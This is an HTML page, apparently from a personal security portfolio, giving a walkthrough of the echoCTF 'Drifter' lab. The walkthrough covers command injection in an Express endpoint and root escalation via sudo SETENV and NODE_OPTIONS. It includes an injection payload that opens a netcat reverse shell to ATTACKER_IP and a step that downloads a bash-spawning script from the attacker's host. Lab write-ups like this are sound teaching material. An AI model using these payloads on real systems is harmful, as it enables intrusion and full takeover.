@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Drifter (echoCTF) &mdash; SAMPSON QUARMY, SOKPOLI</title>
+  <meta name="description" content="echoCTF Drifter walkthrough: Express command injection on /add and root escalation via sudo SETENV and NODE_OPTIONS.">
+  <link rel="stylesheet" href="../../../assets/css/main.css">
+</head>
+<body class="theme-ctf">
+  <div class="wrap">
+    <nav class="topbar" aria-label="Primary">
+      <a class="brand" href="../../../index.html">SAMPSON QUARMY, SOKPOLI <span class="handle">/@_0&times;h4sh</span></a>
+      <div class="nav-links">
+        <a href="../../../index.html">Overview</a>
+        <a href="../../../security/index.html">Security</a>
+        <a href="../../../engineering/index.html">Engineering</a>
+        <a href="../../index.html" aria-current="page">CTFs</a>
+      </div>
+    </nav>
+
+    <div class="crumb">
+      <a href="../../../security/index.html#ctfs">Security</a> /
+      <a href="../../index.html">CTFs</a> /
+      echoCTF / Drifter
+    </div>
+
+    <article class="writeup">
+      <div class="eyebrow">echoCTF &middot; Linux &middot; Node.js</div>
+      <h1>Drifter</h1>
+      <p>
+        Walkthrough covering port enumeration, OS command injection on a Node.js/Express endpoint, and
+        privilege escalation to root through <code>sudo SETENV</code> and <code>NODE_OPTIONS</code>.
+      </p>
+
+      <h2>1. Target Enumeration</h2>
+      <p>Scanned port 1337 with Nmap and checked HTTP headers:</p>
+      <pre><code>nmap -sVC -T4 -Pn -p 1337 &lt;TARGET_IP&gt;</code></pre>
+      <ul>
+        <li>Port 1337 is open, running Node.js with Express on Linux.</li>
+      </ul>
+      <pre><code>curl -I http://&lt;TARGET_IP&gt;:1337</code></pre>
+
+      <h2>2. Source Analysis &amp; Command Injection</h2>
+      <p>
+        The web app exposes a form that submits <code>POST /add</code> with a single <code>vmname</code> parameter.
+        Submitting normal input returns an error referencing <code>vagrant</code>:
+      </p>
+      <pre><code>{"error": "/bin/sh: 1: vagrant: not found"}</code></pre>
+      <p>This indicates unsanitized shell interpolation along the lines of:</p>
+      <pre><code>const { exec } = require('child_process');
+exec(`vagrant ${vmname}`, callback);</code></pre>
+
+      <h2>3. Exploiting Command Injection</h2>
+      <p>Confirmed code execution by chaining <code>id</code> onto <code>vmname</code>:</p>
+      <pre><code>curl -s -X POST http://&lt;TARGET_IP&gt;:1337/add -d 'vmname=box; id'</code></pre>
+
+      <p>Started a listener locally and triggered a reverse shell back to port 4444:</p>
+      <pre><code># Attacker
+nc -lvnp 4444
+
+# Target trigger
+curl -s -X POST http://&lt;TARGET_IP&gt;:1337/add \
+  -d 'vmname=box; nc -e /bin/bash ATTACKER_IP 4444'</code></pre>
+      <p>This returned an interactive shell as the <code>ETSCTF</code> user.</p>
+
+      <h2>4. Privilege Escalation via Sudo</h2>
+      <p>Checking sudo permissions showed <code>SETENV</code> enabled for Node on <code>/app/cli.js</code>:</p>
+      <pre><code>sudo -l
+# (ALL) SETENV: NOPASSWD: /usr/bin/node /app/cli.js</code></pre>
+
+      <p>
+        Because <code>SETENV</code> preserves environment variables across <code>sudo</code>, <code>NODE_OPTIONS</code>
+        can preload an arbitrary JavaScript module before <code>/app/cli.js</code> executes.
+      </p>
+
+      <p>Created <code>pwn.js</code> locally and served it over HTTP:</p>
+      <pre><code># Local pwn.js
+require('child_process').spawnSync('/bin/bash', ['-i'], {stdio: 'inherit'});
+
+# Serve locally
+python3 -m http.server 8000</code></pre>
+
+      <p>Fetched <code>pwn.js</code> onto the target and triggered it via <code>NODE_OPTIONS</code>:</p>
+      <pre><code>cd /tmp
+curl http://&lt;ATTACKER_IP&gt;:8000/pwn.js -o pwn.js
+cd /app
+sudo NODE_OPTIONS="--require /tmp/pwn.js" /usr/bin/node /app/cli.js</code></pre>
+
+      <p>Verified root privileges:</p>
+      <pre><code>whoami &amp;&amp; id
+# root</code></pre>
+    </article>
+
+    <footer>
+      <span>SAMPSON QUARMY, SOKPOLI &middot; echoCTF &middot; Drifter</span>
+      <div class="footer-links">
+        <a href="../../index.html">All CTFs</a>
+        <a href="../../../security/index.html#ctfs">Security Portfolio</a>
+      </div>
+    </footer>
+  </div>
+  <script src="../../../assets/js/site.js"></script>
+</body>
+</html>
